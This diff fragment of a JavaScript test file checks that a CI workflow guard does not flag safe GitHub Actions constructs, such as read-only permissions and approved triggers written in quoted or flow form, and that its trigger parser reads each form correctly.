+    ['read-only top-level permissions', 'permissions:\n  contents: read\n'],
+    ['quoted "contents": "read"', 'permissions:\n  "contents": "read"\n'],
+    ['empty permissions map on the gate job', '  ci-gate:\n    permissions: {}\n'],
+    ['read-only gh api (no mutating verb)', '    steps:\n      - run: gh api repos/o/r --jq .default_branch\n'],
+    ["approved $ErrorActionPreference = 'Stop'", "    steps:\n      - run: $ErrorActionPreference = 'Stop'; dotnet build\n"],
+    ['echo containing the word deployment', '    steps:\n      - run: echo "green CI does not authorize deployment"\n'],
+    ['github.ref in a concurrency group', 'concurrency:\n  group: ${{ github.workflow }}-${{ github.ref }}\n'],
+    // Approved triggers in quoted / flow form must NOT fire the banned-trigger detector.
+    ['quoted approved triggers', 'on:\n  "pull_request":\n  "push":\n    branches: [main]\n  "workflow_dispatch":\n'],
+    ['flow-style approved triggers', 'on: {pull_request: {}, push: {branches: [main]}, workflow_dispatch: {}}\n'],
+  ];
+
+  const falsePositives = MUST_IGNORE
+    .filter(([, yaml]) => realDetectors(yaml).length > 0)
+    .map(([n, yaml]) => `${n} -> fired: ${realDetectors(yaml).join(', ')}`);
+  assert.deepEqual(
+    falsePositives, [],
+    'The CI guard flagged safe constructs. False positives get guards deleted:\n  ' + falsePositives.join('\n  ')
+  );
+});
+
+test('guard self-test: extractTriggers reads quoted and flow-style approved sets correctly', () => {
+  const expected = ['pull_request', 'push', 'workflow_dispatch'].sort();
+  const forms = {
+    'block, unquoted': 'on:\n  pull_request:\n  push:\n    branches: [main]\n  workflow_dispatch:\n',
+    'block, double-quoted keys': 'on:\n  "pull_request":\n  "push":\n  "workflow_dispatch":\n',
+    "block, single-quoted keys": "on:\n  'pull_request':\n  'push':\n  'workflow_dispatch':\n",
+    'flow mapping': 'on: {pull_request: {}, push: {branches: [main]}, workflow_dispatch: {}}\n',
+  };
+  for (const [label, yaml] of Object.entries(forms)) {
+    const got = [...(extractTriggers(yaml) || new Set())].sort();
+    assert.deepEqual(got, expected, `extractTriggers misread the ${label} form: ${JSON.stringify(got)}`);
+  }
+});
